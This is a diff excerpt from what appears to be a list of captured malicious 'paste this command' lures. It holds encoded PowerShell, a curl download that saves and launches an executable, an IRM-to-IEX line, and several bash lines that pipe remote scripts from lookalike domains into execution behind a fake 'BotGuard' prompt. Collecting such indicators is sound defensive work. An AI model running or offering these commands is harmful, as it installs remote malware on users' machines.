@@ -15,7 +15,6 @@ powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgA
 $p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit
 IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX
 cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\";
-/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '9g4ne06u.hurricanewoodwork.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'dww16vl1.mediathailandeducation.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'n6xuj0to.mediathailandeducation.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'po9af2c6.mediathailandeducation.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
